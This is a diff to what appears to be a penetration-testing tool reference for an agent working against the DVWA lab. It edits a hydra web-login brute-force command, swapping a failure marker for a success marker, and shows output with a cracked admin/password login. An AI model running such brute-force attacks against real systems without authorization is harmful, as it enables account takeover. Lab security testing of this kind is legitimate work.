@@ -128,9 +128,9 @@ layout is not.
 
 ## 8. hydra — web login brute force (exploit tooling, added this step)
 
-- **Command:** `hydra -l <user> -P <small-list> -s <port> <host> http-get-form "<path>:username=^USER^&password=^PASS^&Login=Login:F=<fail text>:H=Cookie\: <cookie>"`
+- **Command:** `hydra -l <user> -P <small-list> -s <port> <host> http-get-form "<path>:username=^USER^&password=^PASS^&Login=Login:H=Cookie\: <cookie>:S=<success text>"`
   - **Non-destructive / NOT a DoS:** a SMALL fixed password list (the agent's weak-credential list), not a flood — it only submits login attempts and changes nothing.
-  - `F=` is the DVWA failure marker (`Username and/or password incorrect.`); `H=` passes the authenticated cookie.
+  - `S=` is the DVWA success marker (`Welcome to the password protected area`) and must come last; `H=` passes the authenticated cookie.
 - **Raw output (text):**
   ```
   [80][http-get-form] host: dvwa   login: admin   password: password
